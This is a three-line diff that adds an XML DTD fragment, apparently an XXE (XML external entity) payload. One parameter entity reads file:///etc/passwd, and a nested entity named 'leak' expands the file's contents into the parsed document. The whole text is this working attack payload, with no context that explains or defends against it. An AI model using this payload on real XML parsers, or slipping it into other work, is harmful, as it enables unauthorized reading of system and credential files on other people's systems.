@@ -1,0 +1,3 @@
+<!ENTITY % file SYSTEM "file:///etc/passwd">
+<!ENTITY % eval "<!ENTITY leak '&#x26;%file;;'>">
+%eval;
